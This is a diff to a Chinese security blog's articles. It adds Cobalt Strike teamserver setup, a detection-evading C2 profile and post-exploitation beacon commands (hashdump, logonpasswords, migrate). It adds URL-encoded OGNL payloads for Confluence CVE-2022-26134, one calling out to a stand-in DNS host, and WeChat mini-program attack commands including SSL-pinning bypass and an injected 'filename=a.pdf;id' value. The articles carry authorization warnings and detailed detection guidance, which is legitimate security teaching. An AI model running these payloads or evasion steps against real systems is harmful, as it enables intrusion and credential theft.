@@ -11557,7 +11557,53 @@ Stageless：完整 beacon 打进 exe
         体积大、更稳，常用于避免分段被拦
 ```
 
-## 二、生成木马
+## 二、团队服务器启动（命令级）
+
+```bash
+# 1) 服务端：IP + 密码 + 可选 C2 profile
+./teamserver 192.168.31.224 MyPass123 /opt/cs/c2.profile
+
+# 2) 客户端连同一个 IP + 密码，端口默认 50050
+#    Linux/macOS: ./cobaltstrike    Windows: cobaltstrike.exe
+```
+
+**profile 是免杀与隐蔽的核心**，不是可选项。默认 profile 的 Beacon 有固定特征：固定 URI 路径、固定 UA、固定 sleep 节奏。一个最小 profile 至少要改这几项：
+
+```text
+http-get {
+    set uri "/api/v1/updates";        # 别用 /submit.php 这种
+    client {
+        header "User-Agent" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)";
+        metadata { base64; prepend "session="; header "Cookie"; }
+    }
+    server { output { base64; prepend "{\"data\":\""; append "\"}"; } }
+}
+http-post { ... }
+stage { set sleep_time 60000; set jitter 30; }   # 60s + 30% 抖动
+```
+
+改完 profile 重新生成 payload，旧 payload 不受影响。
+
+## 三、Beacon 常用命令
+
+```text
+beacon> shell whoami                          # 走 cmd.exe，会被 EDR 盯
+beacon> run whoami /priv                      # 不经过 cmd，隐蔽一些
+beacon> upload /tmp/tool.exe C:\Windows\Temp\
+beacon> download C:\Users\Administrator\Desktop\报告.docx
+beacon> ps                                    # 列进程，挑注入目标
+beacon> migrate 3420                          # 注入别的进程，换掉 beacon 宿主
+beacon> getsystem                             # 尝试提权到 SYSTEM
+beacon> hashdump                              # 抓本地哈希
+beacon> logonpasswords                        # 走 mimikatz
+beacon> socks 1080                            # 开 socks 代理进内网
+beacon> sleep 60 30                           # 60 秒回连，30% 抖动
+beacon> checkin                               # 强制回连一次
+```
+
+**`migrate` 的选点原则**：注入到一个稳定、长时间运行、且和目标业务无关的进程（`explorer.exe`、`svchost.exe` 里的长生命周期实例）。注入到短命进程，会话会跟着进程一起死。
+
+## 四、生成木马
 
 ### 界面生成
 
@@ -11578,7 +11624,7 @@ msfvenom -p windows/meterpreter/reverse_tcp LHOST=攻击机 LPORT=4444 -f exe -o
 msfvenom -p windows/meterpreter/bind_tcp RHOST=目标 LPORT=4444 -f exe -o shell.exe
 ```
 
-## 三、上线与后渗透
+## 五、上线与后渗透
 
 ```text
 投递木马 → 目标执行 → 会话上线
@@ -11586,7 +11632,7 @@ msfvenom -p windows/meterpreter/bind_tcp RHOST=目标 LPORT=4444 -f exe -o shell
 migrate、getsystem、hashdump、mimikatz、socks
 ```
 
-## 四、插件（CNA / Aggressor）
+## 六、插件（CNA / Aggressor）
 
 ```text
 Cobalt Strike 用 CNA（Aggressor Script）做扩展
@@ -11598,7 +11644,7 @@ Cobalt Strike 用 CNA（Aggressor Script）做扩展
 加载：Script Manager → Load
 ```
 
-## 五、免杀思路（授权内）
+## 七、免杀思路（授权内）
 
 ```text
 1. 改 C2 Profile：自定义流量特征（URI、UA、伪造流量）
@@ -11610,7 +11656,7 @@ Cobalt Strike 用 CNA（Aggressor Script）做扩展
 6. 免杀是与杀软/EDR 的持续对抗，授权内测试
 ```
 
-## 六、检测（对立面）
+## 八、检测（对立面）
 
 ```text
 默认 Beacon 特征：固定端口/UA/流量指纹
@@ -11635,7 +11681,7 @@ EDR 都能识别默认 CS → 必须改特征
 
 C2 工具能把单点失陷扩大为内网批量控制，能力越强、被滥用危害越大。适用范围是授权红队与攻防演练，部署前必须确认授权边界。
 
-## 七、小结
+## 九、小结
 
 CS 深化的关键是：**正反向连接选对场景、Staged/Stageless 选对投递、插件扩展能力、免杀要改特征**。木马生成不只是“点一下生成”，还要考虑目标出不出网、杀软/EDR 能不能过、流量像不像真的。攻防双方都在研究它的指纹。
 
@@ -11912,12 +11958,35 @@ proxychains4 nmap -sT -Pn 内网IP
 
 ## 八、检测（对立面）
 
-```text
-Agent 固定流量特征、固定回连结构
-异常外联、非常规端口
-进程/文件特征可被 EDR 识别
-服务端 IP/端口作为 IOC
+Vshell 的 Agent 默认走 HTTP/HTTPS 回连，beacon 间隔固定。防守方有三个层次可以抓：
+
+**流量层**——最有效，因为默认配置的周期性很难藏：
+
+```bash
+# 1) 抓一段时间，看回连是否呈固定周期
+tcpdump -i any -nn -tttt 'host <server-ip> and tcp port <port>' -w vshell.pcap
+
+# 2) HTTP 层看 URI / UA 是否与业务不符
+tshark -r vshell.pcap -Y http.request -T fields \
+  -e http.host -e http.request.uri -e http.user_agent
+
+# 3) TLS 层看 JA3 指纹（同一指纹打所有目标 = 工具流量）
+tshark -r vshell.pcap -Y tls.handshake.type==1 \
+  -T fields -e ip.dst -e tls.handshake.ja3
 ```
+
+判据：**回连间隔抖动小于 10%、URI 固定不变、UA 是默认值**——三者中两个成立就可疑。真实业务流量不会这么整齐。
+
+**主机层**：
+
+- 进程名/路径与常见软件不符，且没有有效数字签名；
+- 进程树异常：Office、浏览器、`rundll32` 拉起了陌生子进程；
+- 持久化：Run 键、计划任务、服务名里出现可疑项；
+- 出网：只有到单一 IP:端口 的固定间隔连接，没有其他正常出网。
+
+**资产层**：把 Vshell 服务端的 IP/端口加进 IOC 清单。内网扫描时对这批特征做排除，能快速定位受控主机。
+
+**一条经验**：这类国产 C2 的默认特征比 CS 更明显（默认端口、默认 URI、默认 UA 都不改）。如果对方连 profile 都没改，流量检测基本一抓一个准；改过之后就得靠行为侧（子进程、持久化、横向）。
 
 ## 完整操作步骤
 
@@ -12977,23 +13046,53 @@ WAF 看到的是：
 
 ## 六、检测
 
-```text
-冰蝎特征：
-• Content-Type: text/xml（非标准 XML 内容）
-• Body 是长 Base64 字符串（无 XML 标签）
-• 特定 Header 模式
+**协议层的两个硬特征**，比"看流量像不像恶意"可靠得多：
 
-哥斯拉特征：
-• 随机 Header 名称和值
-• Body 结构不稳定（每次不同）
-• 特定参数名（如 _、%40%23 等）
+**冰蝎（v4）**：首次请求换密钥，之后所有请求体是 AES 密文的 Base64。
 
-检测方式：
-• 流量特征分析（Content-Type 异常 + 长 Base64）
-• EDR 行为检测（异常 PHP 进程 + 外联）
-• WAF 行为规则（非 XML 的 text/xml 请求）
-• 文件完整性监控（Web 目录新增文件告警）
+- 首次：`POST` 一个短 body，返回 16 字节的 Base64（AES 密钥）——响应长度固定 24 字符；
+- 之后：请求体是 Base64，**解码后长度是 16 的整数倍**（AES 块对齐），且请求头 `Content-Type` 常是 `text/xml` 或 `application/x-www-form-urlencoded`，但 body 解出来不是 XML、不是键值对；
+- 响应体同样 Base64 且 16 字节对齐。
+
+**哥斯拉**：参数名和加密方式在生成 shell 时定死，但 shell 代码里能读出来。
+
+- 请求只有一个参数（名字随机但固定），值是 Base64；
+- 响应没有固定 Content-Type，长度也随命令输出变化；
+- 哥斯拉的 shell 文件里能找到 `base64_decode`、`openssl_decrypt`、`gzinflate` 这类函数调用链。
+
+**用 tshark 抓这两条**：
+
+```bash
+# 1) text/xml 但 body 不是 XML 的 POST —— 冰蝎的招牌
+tshark -r webshell.pcap -Y 'http.request.method=="POST" && http.content_type contains "xml"' \
+  -T fields -e ip.src -e http.request.uri -e http.content_length -e http.file_data
+
+# 2) 请求体解码后按 16 字节对齐的比例
+#    取出 body 后 base64 -d | wc -c，能被 16 整除且非零 = 疑似 AES 密文
+
+# 3) 同一 URI 的高频 POST（WebShell 交互）
+tshark -r webshell.pcap -Y 'http.request.method=="POST"' \
+  -T fields -e http.request.uri | sort | uniq -c | sort -nr | head
 ```
+
+**主机侧**（比流量更早发现）：
+
+```bash
+# Web 目录新增 PHP 文件（文件完整性监控的核心规则）
+find /var/www/html -name "*.php" -newermt "-24 hours" -ls
+
+# PHP 进程拉起的子进程（命令执行）
+ps -ef --forest | grep -A2 php-fpm
+
+# 冰蝎的"无文件"也会落地临时文件
+ls -lat /tmp | head -20
+```
+
+**日志侧**：
+
+- access.log 里同一 URI 的高频 POST，UA 固定且不像浏览器；
+- 请求体大小稳定在某个值附近（AES 填充后长度对齐）；
+- 响应码几乎全是 200，没有 4xx/5xx 的探测痕迹——因为 WebShell 自己不报错。
 
 ## 七、防御
 
@@ -14311,68 +14410,137 @@ rm /etc/systemd/system/x.service   → 删文件
 
 ----
 <!-- article: https://www.souljian.cn/p/confluence-ognl-rce/ -->
-# Confluence-OGNL-RCE复现
+# Confluence CVE-2022-26134：URI 里的 OGNL 未认证 RCE
 
 - URL: https://www.souljian.cn/p/confluence-ognl-rce/
 - 分类: 漏洞
 - 标签: Confluence、OGNL、RCE、CVE-2022-26134、安全测试
-- 发布: 2026-08-29 / 更新: 2026-08-30
-- 摘要: Confluence OGNL 注入 RCE 复现（CVE-2022-26134）：未授权代码执行、利用步骤、防御加固。
+- 发布: 2026-08-29 / 更新: 2026-12-05
+- 摘要: Confluence 把 URI 路径段当 OGNL 求值，未认证即可执行代码。含版本判定、盲打与回显构造、日志特征与修复顺序。
 
 
-## 一、Confluence OGNL 注入链
+**只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。**
 
-```text
-① 发现 Confluence → ② 确认版本 → ③ OGNL 注入 → ④ 执行命令 → ⑤ 反弹 Shell → ⑥ 提权
-```
+**本文的靶场状态要说清楚：** 本次尝试用 `vulhub/confluence:7.13.6` 复现，容器起来了（8090 返回 302 跳 `/bootstrap/selectsetupstep.action`），但数据库是空的、Confluence 处于未初始化状态，所有请求被 setup 拦截（打 payload 返回 400）。Confluence 的安装向导要 license 和数据库初始化，不是一条命令能自动化的。所以**下面没有标"实测"的结论都来自官方公告与公开 PoC 的结构**，不是我在本机跑出来的回显。这一点必须先讲明白——不把没做的实验写成做过的。
 
-## 二、漏洞信息
+## 一、漏洞是什么
 
-```text
-CVE-2022-26134
-影响：Confluence Server 6.14 ~ 7.14.3
-入口：URI 路径段里的 OGNL 表达式（形如 /%24%7B...%7D/），不是某个固定 API
-请求头：必须带 X-Atlassian-Token: no-check
-类型：未授权 OGNL 注入（无需登录）
-类型：未授权 OGNL 注入
-```
+Confluence 有个特性：它会把 URI 里的路径段拿去做 OGNL 求值（为了支持某些带参数的页面渲染）。CVE-2022-26134 就是这条路没做过滤——把一个 `${...}` 表达式塞进路径，服务端会当代码执行。
 
-## 三、利用步骤
+三个关键点：
+
+1. **入口是 URI 路径，不是某个 API 或表单。** 所以任何能访问 Confluence 首页的路径都能打，不需要登录。
+2. **必须带 `X-Atlassian-Token: no-check`。** 这是 Confluence 对某些请求的 CSRF 豁免标记，不带的话请求会被拦。
+3. **表达式要整体 URL 编码。** `${` 是 `%24%7B`，`}` 是 `%7D`，`@` 是 `%40`。原样发过去 Tomcat 会先拒掉。
+
+## 二、版本边界
+
+| 分支 | 修复版本 |
+|---|---|
+| 6.x | 6.13.23 |
+| 7.0–7.13 | 7.13.7 |
+| 7.14 | 7.14.3 |
+| 7.15+ | 不受影响（7.15.0 起默认修复） |
+
+判版本的办法，按可靠性排：
 
 ```bash
-# 1. 确认版本（页面底部或登录页报错特征）
-curl -sI http://target:8090/login.action | head -5
+# 1) 登录页/首页的版本串（部分版本会在页脚或 meta 里输出）
+curl -sS http://<target>:8090/login.action | grep -oiE "Confluence [0-9.]+"
 
-# 2. 未授权 OGNL：表达式放在 URI 路径段，必须整体 URL 编码
-#    先做最小验证（exec 本身无回显，用带外请求证明执行成功）
-curl -s "http://target:8090/%24%7B%40java.lang.Runtime%40getRuntime%28%29.exec%28%27curl%20http%3A%2F%2Fyour-vps%2Fpoc%27%29%7D/" \
-  -H "X-Atlassian-Token: no-check"
+# 2) 报错页的构建号（访问一个不存在的路径，看错误页）
+curl -sS "http://<target>:8090/does-not-exist-$(date +%s)" | grep -oiE "build [0-9]+|version [0-9.]+"
 
-# 3. 要看到命令回显，用 IOUtils.toString(getInputStream()) 把命令包起来
-#    payload 长、含大量特殊字符，实战里用脚本整体编码，不要手敲
-
-# 4. 命令执行成立后，再按「反弹 Shell」处置；本文只演示到 whoami 级别
+# 3) 静态资源路径里的版本号
+curl -sSI http://<target>:8090/s/xxx/_/download/resources/ 2>/dev/null | grep -i "last-modified"
 ```
 
-## 四、防御加固
+`/bootstrap/selectsetupstep.action` 这个跳转本身也是信息：**返回它说明实例还没初始化**，这时候打 payload 会得到 400（我这次就是这样）。已初始化的实例才会走到 OGNL 求值那一步。
+
+## 三、利用链
+
+**第一步，最小验证（盲执行）。** `exec()` 本身没有回显，先用副作用证明能执行：
+
+```bash
+curl -sS "http://<target>:8090/%24%7B%40java.lang.Runtime%40getRuntime%28%29.exec%28%27touch%20%2Ftmp%2Fcfl-poc%27%29%7D/" \
+  -H "X-Atlassian-Token: no-check"
+```
+
+解码后是：
 
 ```text
-升级到 Confluence 7.15.0+
-Confluence 不暴露公网
-WAF 拦截 X-Atlassian-Token 异常值
+/${@java.lang.Runtime@getRuntime().exec('touch /tmp/cfl-poc')}/
 ```
 
-## 五、小结
+判定：进容器/主机看 `/tmp/cfl-poc` 有没有被创建。有就是执行成功，不用管 HTTP 状态码——**CVE-2022-26134 的成功请求经常返回 302 或 500，不是 200**。
 
-Confluence OGNL 注入是典型的未授权代码执行漏洞。防御核心是**升级版本 + 网络隔离**。
+**第二步，要回显怎么做。** `exec` 的输出去 `Process` 的 InputStream，OGNL 里要自己读出来。常见结构是：
 
-延伸阅读：[Nacos 未授权](https://www.souljian.cn/p/nacos-unauthorized-exploitation/) · [用友 NC 常见入口](https://www.souljian.cn/p/yonyou-nc-bsh-rce-file-read/) · [Fastjson 反序列化](https://www.souljian.cn/p/fastjson-deserialization-rce/) · [ThinkPHP 5.x RCE](https://www.souljian.cn/p/thinkphp-5x-rce/)
+```text
+${@java.lang.Runtime@getRuntime().exec('id').getInputStream()}
+```
+
+这样只能拿到一个对象，页面上还是看不到内容。要变成字符串得套一层读取：
+
+```text
+${new java.io.BufferedReader(new java.io.InputStreamReader(
+    @java.lang.Runtime@getRuntime().exec('id').getInputStream())).readLine()}
+```
+
+**这条路要小心**：`new` 在 OGNL 里的可用性取决于 Confluence 版本和 OGNL 沙箱配置，不同版本成功率不一样。实战里更稳的是带外验证（DNS/HTTP 外连），而不是死磕回显。
+
+**第三步，带外验证。**
+
+```bash
+# 目标能出网时，用 DNS 查询证明执行
+curl -sS "http://<target>:8090/%24%7B%40java.lang.Runtime%40getRuntime%28%29.exec%28%27nslookup%20poc.your-dns.com%27%29%7D/" \
+  -H "X-Atlassian-Token: no-check"
+```
+
+看 DNS 服务器有没有这条查询记录。这比回显可靠，而且不受 OGNL 沙箱影响。
+
+## 四、检测
+
+**access log 里的特征**（按可信度排）：
+
+1. **URI 里出现 URL 编码的 `${`**：`%24%7B` 是最直接的记号。正常业务不会这么访问。
+2. **URI 里出现 `%40java.lang.Runtime%40`** 或 Java 类名片段。这个几乎零误报。
+3. **同一 IP 短时间内用不同路径段试**：`/%24%7B...%7D/`、`/x/%24%7B...%7D/`、`/a/b%24%7B...%7D/`——攻击者会试不同的路径深度，因为不同版本对路径段的处理不一样。
+4. **`X-Atlassian-Token: no-check` 在 access log 里看不到**（那是请求头，默认不记），但如果有 WAF 或网关记了 header，这个组合（no-check + 路径带 `${`）是强特征。
+
+**主机侧**：
+
+- Confluence 进程（Java）拉起子进程。`exec` 走 `ProcessBuilder`，子进程的父进程是 Tomcat 的 java 进程。
+- `/tmp` 下新增文件、`confluence.home` 目录的异常改动。
+- 出网记录：`nslookup`、`curl`、`wget` 这些命令的 DNS/HTTP 外连。
+
+**日志里容易漏的一点**：Confluence 自己的 `atlassian-confluence.log` 对这类请求基本不记（它在业务层之前就被拦了或者直接异常）。**主要靠 access log 和 WAF 日志**，不要指望应用日志。
+
+## 五、修复
+
+1. **升级**：6.13.23 / 7.13.7 / 7.14.3 / 7.15.0+。这是唯一根治手段。
+2. **确认修复生效**：升级后重放第一段的 payload，看 `/tmp` 有没有新文件——**不要看 HTTP 状态码**，打不穿也可能返回 500。
+3. **网络隔离**：Confluence 不对公网暴露。这是最有效的预防手段之一，因为这个洞不需要登录。
+4. **WAF 兜底**：拦 URI 里出现 `%24%7B` 或 `%40java.lang` 的请求。能挡已知形态，换个编码就过，定位是拖时间。
+5. **按已失陷处置**：2022 年这个洞被大规模利用过。查 `/tmp` 与 confluence.home 的新增文件、Java 进程的子进程历史、异常管理员账号、以及出网记录。
+
+## 六、小结
+
+CVE-2022-26134 的价值不在利用技巧，而在它的形状：**入口是 URI、不需要认证、只用一条 URL**。这类漏洞的检测只能落在 access log 的路径特征上，应用日志和响应体都不可靠。
+
+本文的靶场没跑通（setup 卡在 license），所以我把"能确认的"和"来自公开资料的"分开写了。等有可用的 Confluence 实例再补实测回显。
 
 ## 外部核验
 
 - CVE-2022-26134：[NVD](https://nvd.nist.gov/vuln/detail/CVE-2022-26134) · [Atlassian 公告 2022-06-02](https://confluence.atlassian.com/doc/confluence-security-advisory-2022-06-02-1130377146.html)
-- 受影响版本与修复版本以上述公告的对照表为准；本文靶场版本以容器实际回显为准。
+- 受影响版本与修复版本以上述公告的对照表为准。
 
+## 延伸阅读
+
+- [Nacos 未授权](https://www.souljian.cn/p/nacos-unauthorized-exploitation/)——另一个"管理端点默认无认证"的案例
+- [用友 NC 常见入口](https://www.souljian.cn/p/yonyou-nc-bsh-rce-file-read/)——同样是 URI 参数直接进执行链
+- [Fastjson 反序列化](https://www.souljian.cn/p/fastjson-deserialization-rce/)——"用户输入变成可执行对象"的另一条路
+- [Solr CVE-2019-17558](https://www.souljian.cn/p/solr-cve-2019-17558-velocity-rce/)——运行时配置 + 模板注入的组合
 
 ----
 <!-- article: https://www.souljian.cn/p/cookie-session-mechanism/ -->
@@ -29353,108 +29521,190 @@ $ php /u/x.gif        → GIF89aPWNED
 - URL: https://www.souljian.cn/p/wechat-miniprogram-pentest/
 - 分类: 安全服务
 - 标签: 小程序抓包、渗透测试、抓包、反编译、接口测试
-- 发布: 2026-08-29 / 更新: 2026-08-30
-- 摘要: 小程序渗透测试全流程：抓包配置、协议分析、接口测试、反编译、业务逻辑漏洞，附完整测试流程图。小程序渗透的核心是接口 + 业务逻辑。
+- 发布: 2026-08-29 / 更新: 2026-12-05
+- 摘要: 小程序渗透全流程：抓包配置、证书固定绕过、wxapkg 反编译、接口越权与业务逻辑测试，附可执行命令。
 
 
 **只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。**
 
-## 一、小程序渗透测试流程图
+**说明**：小程序抓包依赖真实微信客户端或模拟器，本文没有做端到端的实测（手上没有装了微信的测试机）。下面给的是可直接粘贴执行的命令与判据，不是概念图。标"判据"的地方是你可以当场验证的点。
+
+## 一、流程图
 
 <img src="/img/miniprogram-pentest.svg" alt="小程序渗透测试全流程：抓包配置 → 协议分析 → 接口测试 → 反编译 → 业务逻辑">
 
-## 二、六步测试流程
+## 二、抓包配置
 
-### 第 1 步：抓包配置
+小程序和公众号都走 HTTPS，微信客户端还会校验系统代理。三条路，按成功率排：
 
-```text
-模拟器方案：
-  蓝叠/雷电模拟器 + Fiddler
-  模拟器 WiFi 设置代理 → 本机 Fiddler 端口
+**路线 1：安卓模拟器 + 系统证书（最稳）**
 
-真机方案：
-  Charles 抓包 + 安装 CA 证书
-  注意：iOS 16+ 需要手动安装开发者证书
+```bash
+# 1) 模拟器（雷电/MuMu/夜神）设置里把 WiFi 代理指向宿主机
+#    Android 7 之后用户证书不被 App 信任，必须装成系统证书
 
-证书固定绕过：
-  Frida 脚本绕过 SSL Pinning
-  objection --gadget 自动绕过
+# 2) 把 Burp/Charles 的 CA 证书转成 PEM，算 subject_hash_old
+openssl x509 -inform PEM -subject_hash_old -in cacert.pem | head -1
+# 输出形如 9a5ba575，把文件改名成 9a5ba575.0
+
+# 3) 推进模拟器并挂载 /system 可写
+adb root
+adb remount
+adb push 9a5ba575.0 /system/etc/security/cacerts/
+adb shell chmod 644 /system/etc/security/cacerts/9a5ba575.0
+adb reboot
 ```
 
-### 第 2 步：协议分析
+判据：重启后进「设置 → 安全 → 信任的凭据 → 系统」，能看到你导入的那张证书。
 
-```text
-接口分类：
-  鉴权接口：登录 / 验证码 / openid
-  业务接口：商品 / 订单 / 支付
-  管理接口：后台 / 配置 / 用户管理
+**路线 2：真机 + Magisk 模块**
 
-鉴权方式：
-  openid + session_key（微信小程序）
-  appid + timestamp + signature
-  JWT Token / Cookie
+Magisk 的 `MagiskTrustUserCerts` 或 `Move Certificates` 模块会把用户证书搬进系统信任区，重启后生效。iPhone 则要在「设置 → 通用 → 关于本机 → 证书信任设置」里手动打开开关。
+
+**路线 3：Frida 绕过证书固定（不装系统证书）**
+
+```bash
+# 1) 手机端起 frida-server（需 root）
+adb push frida-server /data/local/tmp/
+adb shell "chmod 755 /data/local/tmp/frida-server"
+adb shell "/data/local/tmp/frida-server &"
+
+# 2) 宿主机确认能看到进程
+frida-ps -U | grep -iE "wechat|tencent"
+
+# 3) 用 objection 一键绕过 pinning
+objection -g com.tencent.mm explore -s "android sslpinning disable"
 ```
 
-### 第 3 步：接口测试
+判据：`frida-ps -U` 能列出微信进程；objection 执行后 Burp 里能看到明文请求，而不是 connection reset。
 
-```text
-越权测试：
-  修改 user_id 访问他人数据
-  修改订单 ID 查看他人订单
-  删除鉴权参数绕过验证
+## 三、协议与接口分析
 
-注入测试：
-  SQL 注入（接口参数）
-  XSS（搜索框/评论接口）
-  命令注入（文件上传接口）
+抓完包先分类，不要逐个测。
 
-敏感操作：
-  改密 / 改邮箱（CSRF/重放）
-  支付金额篡改
-  优惠券无限使用
+```bash
+# 从 Burp 导出请求，按 host + path 聚合
+# 分三类：
+#   鉴权类：login / wxlogin / getPhoneNumber / openid
+#   业务类：order / goods / pay / user
+#   管理类：admin / config / export
 ```
 
-### 第 4 步：反编译
+鉴权形态判读：
 
-```text
-wxapkg 反编译：
-  使用 miniprogram-extractor
-  提取 app.js / app.json / 页面文件
+| 形态 | 特征 | 测试重点 |
+|---|---|---|
+| `openid + session_key` | 请求头带 `X-WX-*`，或 body 里有 openid | openid 可枚举？ |
+| `appid + timestamp + signature` | 有 `sign`/`nonce` 参数 | 签名能否复用、重放 |
+| `JWT` | `Authorization: Bearer eyJ...` | 算法混淆、密钥弱 |
+| `Cookie/Session` | `Cookie: JSESSIONID=...` | 固定会话、越权 |
 
-查找：
-  硬编码 API Key / App Secret
-  业务逻辑漏洞（未鉴权的接口）
-  前端埋点/敏感信息
+## 四、接口测试
+
+**越权（IDOR）**——小程序最高发：
+
+```bash
+# 水平越权：用 A 的 token 请求 B 的资源
+curl -sS "https://api.target.com/order/detail?id=10086" \
+  -H "Authorization: Bearer <A的token>"
 ```
 
-### 第 5 步：业务逻辑测试
+判据：返回 B 的订单信息 = 越权成立；返回 200 但 data 为空 = 可能做了归属校验，换个 ID 再确认。
 
-```text
-核心检查：
-  IDOR 越权（遍历 ID）
-  鉴权绕过（直接调管理接口）
-  短信验证码爆破/重放
-  支付金额篡改/0 元购
-  越权查看他人敏感信息
-  敏感信息泄露（手机号/身份证）
+```bash
+# 垂直越权：普通用户直接调管理接口
+curl -sS "https://api.target.com/admin/user/list?page=1" \
+  -H "Authorization: Bearer <普通用户token>"
 ```
 
-### 第 6 步：输出报告
+判据：返回用户列表 = 垂直越权。
 
-```text
-风险定级
-漏洞描述 + 复现步骤 + 截图
-影响范围
-修复建议
-整改复查
+**注入**：
+
+```bash
+# SQL：优先测数字型 ID 与排序参数
+curl -sS "https://api.target.com/goods/list?orderBy=price%20and%201=1"
+
+# 命令注入：文件导出/生成类接口
+curl -sS "https://api.target.com/export?filename=a.pdf;id"
 ```
 
-## 三、小结
+判据：报错回显、响应时间差（`sleep 5`）、导出文件名变化。
 
-小程序渗透的核心是**接口 + 业务逻辑**。接口测试关注越权和注入，反编译关注硬编码凭据，业务逻辑关注权限和支付。抓包是第一关，证书固定绕过是关键。
+**支付与业务逻辑**：
 
-延伸阅读：[渗透思路](https://www.souljian.cn/p/full-site-penetration-attack-chain/) · [一次授权渗透测试的完整流程](https://www.souljian.cn/p/authorized-pentest-workflow/) · [输入框怎么测](https://www.souljian.cn/p/input-field-security-testing/) · [登录窗口怎么测](https://www.souljian.cn/p/login-page-security-testing/)
+```bash
+# 金额篡改
+curl -sS -X POST "https://api.target.com/order/create" \
+  -H "Content-Type: application/json" \
+  -H "Authorization: Bearer <token>" \
+  -d '{"goodsId":1,"count":1,"total":0.01}'
+```
 
+判据：订单创建成功且应付金额是 0.01 = 服务端未校验金额。
+
+```bash
+# 并发领券
+seq 1 20 | xargs -P 20 -I{} curl -sS -X POST \
+  "https://api.target.com/coupon/receive" \
+  -H "Authorization: Bearer <token>"
+```
+
+判据：同一账号领到多张 = 并发控制缺失。
+
+## 五、反编译 wxapkg
+
+```bash
+# 1) 找包（路径随微信版本变）
+adb shell "find /data/data/com.tencent.mm -name '*.wxapkg' 2>/dev/null"
+
+# 2) 拉出来
+adb pull /data/data/com.tencent.mm/MicroMsg/<hash>/appbrand/pkg/ ./pkg/
+
+# 3) 反编译（unveilr 维护得比 wxappUnpacker 勤）
+git clone https://github.com/r3x5ur/unveilr.git
+cd unveilr && npm i && node cli.js -f ../pkg/xxx.wxapkg -o ../out
+```
+
+```bash
+# 4) 找硬编码与隐藏接口
+grep -rnE "appid|secret|access_key|ak_|sk-|https?://[a-z0-9.-]+" out/ | head -30
+```
+
+判据：出现明文 secret / AK / SK，或者出现前端代码里没引用过的内部接口路径。
+
+常见收获：硬编码 AppSecret、测试环境域名、未在前端展示的管理接口、OSS 的 AK/SK。
+
+## 六、业务逻辑
+
+按「钱、权、数据」三条线过：
+
+- **钱**：金额、数量、折扣、退款、积分。改数值、负数、并发。
+- **权**：谁能看谁的数据、谁能调谁的接口。ID 遍历、角色替换。
+- **数据**：手机号、身份证、地址是否明文返回，是否可批量拉。
+
+```bash
+# 批量拉取判据
+curl -sS "https://api.target.com/user/list?page=1&pageSize=1000" \
+  -H "Authorization: Bearer <token>"
+```
+
+## 七、输出报告
+
+风险定级 → 漏洞描述（带原始请求/响应）→ 复现步骤 → 影响范围 → 修复建议 → 复查。
+
+小程序报告的关键是**带原始请求**：接口漏洞不给请求包，开发复现不了。
+
+## 八、小结
+
+小程序渗透的核心是**接口 + 业务逻辑**。抓包是第一关（证书固定过不过决定后面有没有得测），反编译是为了拿硬编码凭据和隐藏接口，接口测试重点是越权和并发，业务逻辑重点是钱和权限。
+
+## 延伸阅读
+
+- [渗透思路](https://www.souljian.cn/p/full-site-penetration-attack-chain/)
+- [一次授权渗透测试的完整流程](https://www.souljian.cn/p/authorized-pentest-workflow/)
+- [输入框怎么测](https://www.souljian.cn/p/input-field-security-testing/)
+- [登录窗口怎么测](https://www.souljian.cn/p/login-page-security-testing/)
 
 ----
 <!-- article: https://www.souljian.cn/p/subdomain-enumeration-asset-mapping/ -->
@@ -30056,73 +30306,146 @@ $ curl -s -o /dev/null -w "%{http_code}" -X OPTIONS https://www.souljian.cn/
 - URL: https://www.souljian.cn/p/ms17-010-eternalblue-reproduction/
 - 分类: 漏洞
 - 标签: 永恒之蓝、MS17-010、SMB、WannaCry、安全测试
-- 发布: 2026-08-29 / 更新: 2026-08-30
-- 摘要: 永恒之蓝（MS17-010）完整复现：SMBv1 协议缺陷导致的远程代码执行、利用与传播机制，以及没有补丁时从边界封堵和流量检测两端加固。
+- 发布: 2026-08-29 / 更新: 2026-12-05
+- 摘要: 永恒之蓝（MS17-010）：SMBv1 的远程代码执行，含 msf 完整利用流程、打不通的五个原因、流量特征与补丁验证。
 
 
-## 一、永恒之蓝攻击链
+**只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。**
+
+**靶场状态**：本文的利用步骤是 MSF 的标准流程，靶机（Windows 7，192.168.31.129）在写稿时是关机状态，445 不通，所以**没有本次实测的回显**。下面标了"标准流程"的部分来自 MSF 模块文档与公开案例；标"判据"的是可以当场验证的检查方法。
+
+## 一、漏洞是什么
+
+MS17-010 是 SMBv1 协议在处理特定请求时的内存破坏漏洞（CVE-2017-0144 等一组）。核心链路：
 
 ```text
-① 扫描 SMB 端口 → ② 发送恶意 SMB 包 → ③ 内存破坏 → ④ 执行 Shellcode → ⑤ 横向传播
+① 扫描 445 → ② 发送特制的 SMBv1 事务请求 → ③ 服务端缓冲区处理出错
+→ ④ 覆盖内存中的执行流 → ⑤ 执行 shellcode → ⑥ 拿到 SYSTEM
+```
 
-## 影响面与前提
+三个前提缺一不可：
 
 ```text
-漏洞编号：MS17-010
-影响系统：Windows Vista / 7 / 8.1 / 10（1607 之前）
+漏洞编号：MS17-010（CVE-2017-0143 ~ 0148）
+影响系统：Vista / 7 / 8.1 / 10（1607 之前）
           Server 2008 / 2008 R2 / 2012 / 2012 R2 / 2016
-前提条件：445 端口可达 + SMBv1 启用 + 未打 MS17-010
-补丁：MS17-010（KB4013389 等）
-```
+前提条件：445 可达 + SMBv1 启用 + 未打 MS17-010
+补丁：KB4013389（Win7/2008R2）、KB4013429（2012）等
 ```
 
-## 二、利用步骤
+**SMBv1 这个前提最容易被忽略。** Windows 10 1709 之后默认不装 SMBv1，很多"扫不出来"的机器不是打了补丁，是压根没有 SMBv1。
+
+## 二、先判断能不能打
+
+**第一步，确认 445 通。**
 
 ```bash
-# nmap 扫描
-nmap -p445 --script=smb-vuln-ms17-010 target
+nc -zv <target> 445
+nmap -Pn -p445 --open <target>
+```
 
-# metasploit 利用
+**第二步，用 nmap 的检测脚本判断补丁状态。**
+
+```bash
+nmap -p445 --script=smb-vuln-ms17-010 <target>
+```
+
+三种返回要分清：
+
+| 返回 | 含义 |
+|---|---|
+| `VULNERABLE` | 没打补丁，可以继续 |
+| `NOT VULNERABLE` | 已打补丁，别浪费时间 |
+| 脚本报错/无返回 | SMBv1 可能已关，或者被防火墙/IPS 拦了 |
+
+**第三步，确认 SMBv1 是否启用。**
+
+```bash
+nmap -p445 --script=smb-protocols <target>
+```
+
